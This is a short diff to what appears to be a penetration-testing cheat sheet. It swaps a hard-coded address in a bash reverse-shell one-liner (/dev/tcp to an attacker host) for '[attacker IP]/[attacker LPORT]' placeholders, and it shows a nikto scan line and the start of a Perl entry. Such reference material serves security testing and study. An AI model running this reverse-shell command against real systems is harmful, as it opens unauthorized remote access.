@@ -25,7 +25,7 @@ nikto -h [target ip][optional: port] » Default is port 80
 __Reverse Shells__
 * bash
 ``` 
-bash -i >& /dev/tcp/10.0.0.1/8080 0>&1 
+bash -i >& /dev/tcp/[attacker IP]/[attacker LPORT] 0>&1 
 ```
 * Perl
 ```
